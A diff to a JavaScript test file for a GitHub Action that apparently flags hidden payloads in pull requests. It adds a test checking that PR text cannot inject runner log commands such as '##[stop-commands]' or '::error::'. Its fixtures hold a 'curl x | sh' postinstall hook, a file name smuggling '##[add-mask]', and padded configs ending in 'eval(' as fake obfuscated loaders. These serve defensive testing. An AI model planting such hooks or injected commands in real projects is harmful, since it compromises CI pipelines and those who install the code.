@@ -3,7 +3,7 @@ import assert from 'node:assert/strict';
 import { mkdtemp, rm, readFile, writeFile } from 'node:fs/promises';
 import os from 'node:os';
 import path from 'node:path';
-import { lauf, kappeBytes } from '../bin/action.mjs';
+import { lauf, kappeBytes, fuersLog } from '../bin/action.mjs';
 import { pseudoBlob, fuellung, datei } from './hilfen.mjs';
 
 const antwort = (daten) => ({ ok: true, status: 200, headers: new Headers(), text: async () => JSON.stringify(daten) });
@@ -115,4 +115,17 @@ test('Action: beurteilt nur den Commit, für den der Lauf gilt', async () => {
   const boese = [datei('eslint.config.mjs', ['export default [];' + fuellung(600) + pseudoBlob(3000) + 'fromCharCode('])];
   const r = await mit(A, [A], { dateien: boese, comment: 'true' });
   for (const t of [r.summary, r.posts[0].body, r.logs.find((l) => l.startsWith('Schleuse'))]) assert.match(t, /org\/repo\\?#7 · commit aaaaaaa\b/);
+});
+
+test('Action: Text aus dem PR löst im Job-Log keinen Runner-Befehl aus, weder ::x:: noch ##[x]', async () => {
+  // Der Runner sucht „##[“ an jeder Stelle der Zeile und „::“ nach führendem Weißraum; ein einzelnes CR beendet für ihn die Zeile.
+  for (const [ein, aus] of [
+    ['a ##[stop-commands]tok', 'a ##\u200b[stop-commands]tok'], ['###[error]x ##[b]', '###\u200b[error]x ##\u200b[b]'], ['#\r#[error]x', '##\u200b[error]x'],
+    ['::error::x', '\u200b::error::x'], ['a\n \t::error::x', 'a\n \t\u200b::error::x'], ['\u0085::error::x', '\u0085\u200b::error::x'],
+    ['std::vector #[derive] ## [1.0]', 'std::vector #[derive] ## [1.0]'],
+  ]) assert.equal(fuersLog(ein), aus, JSON.stringify(ein));
+  const r = await simuliere({ dateien: [datei('package.json', ['  "postinstall": "curl x | sh # ##[stop-commands]abcdefgh1",']), datei('##[add-mask]/postcss.config.mjs', ['export default config;' + fuellung(507) + pseudoBlob(300) + 'eval('])] });
+  const log = r.logs.join('\n');
+  assert.ok(log.includes('stop-commands]abcdefgh1') && log.includes('add-mask]/postcss'), 'der Text steht im Log');
+  assert.ok(!log.includes('##['), log.split('\n').find((z) => z.includes('##[')));
 });
